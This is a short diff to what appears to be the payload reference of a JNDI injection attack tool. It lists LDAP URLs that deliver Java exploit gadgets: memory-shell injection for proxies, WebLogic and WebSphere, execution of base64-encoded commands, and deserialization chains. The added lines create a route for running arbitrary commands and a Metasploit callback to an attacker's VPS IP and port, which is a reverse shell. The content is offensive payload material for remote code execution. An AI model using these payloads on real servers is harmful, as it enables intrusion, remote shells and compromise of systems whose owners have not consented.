@@ -40,6 +40,8 @@
     ldap://127.0.0.1:1389/Basic/E-MsTSJproxy/shell/base64params
     ldap://127.0.0.1:1389/Basic/E-WsWeblogic/shell/base64params
     ldap://127.0.0.1:1389/Basic/E-WSWebsphereProxy/shell/base64params
+    ldap://127.0.0.1:1389/Basic/command/base64/base64params
+    ldap://127.0.0.1:1389/Basic/msf/msf/vps_ip/vps_port
 
 [+] ELProcessor Queries
     ldap://127.0.0.1:1389/ELProcessor/M-EX-AllEcho
@@ -78,6 +80,8 @@
     ldap://127.0.0.1:1389/ELProcessor/E-MsTSJproxy/shell/base64params
     ldap://127.0.0.1:1389/ELProcessor/E-WsWeblogic/shell/base64params
     ldap://127.0.0.1:1389/ELProcessor/E-WSWebsphereProxy/shell/base64params
+    ldap://127.0.0.1:1389/ELProcessor/command/base64/base64params
+    ldap://127.0.0.1:1389/ELProcessor/msf/msf/vps_ip/vps_port
 
 [+] Deserialize Queries
     ldap://127.0.0.1:1389/Deserialization/AspectJWeaver/command/Base64/[base64_encoded_cmd]
